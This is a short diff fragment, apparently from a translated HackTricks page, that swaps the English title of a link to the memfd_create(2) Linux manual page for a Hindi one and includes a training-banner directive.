-- [4] [`memfd_create(2)` - Linux manual page](https://man7.org/linux/man-pages/man2/memfd_create.2.html)
+- [4] [`memfd_create(2)` - Linux मैनुअल पृष्ठ](https://man7.org/linux/man-pages/man2/memfd_create.2.html)
 
 {{#include ../../../banners/hacktricks-training.md}}
